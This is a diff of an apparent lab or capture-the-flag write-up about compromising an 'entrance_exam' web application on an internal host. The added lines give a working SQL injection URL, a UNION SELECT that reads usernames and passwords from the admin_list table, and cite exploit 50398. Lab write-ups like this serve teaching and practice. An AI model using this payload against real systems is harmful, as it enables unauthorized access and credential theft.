@@ -29,8 +29,13 @@ Going to `https://10.0.5.31/entance_exam/admin/login.php` gives the option to lo
 ![image](https://github.com/user-attachments/assets/64500228-592e-468b-8134-ac1fcd0541ef)
 ![image](https://github.com/user-attachments/assets/be7c4f66-148c-45af-a5ea-83ea2ac80d7d)
 
+This got me into the system but I still didn't have the root password
 
 ### How you achieved root/Administrative level compromise
+Exploit 50398 should give out the admin password
+Using the SQL injection `https://10.0.5.31/entrance_exam/admin/view_enrollee.php?id=1'+UNION+SELECT+1,2,3,4,5,6,password,username,9,10,11,12,13,14,15+FROM+admin_list;` displayed the admin password
+![Screenshot 2024-10-31 000123](https://github.com/user-attachments/assets/1938584e-8b70-49fc-a87a-f3b2dda77dcc)
+
 
 ### User Flag
 
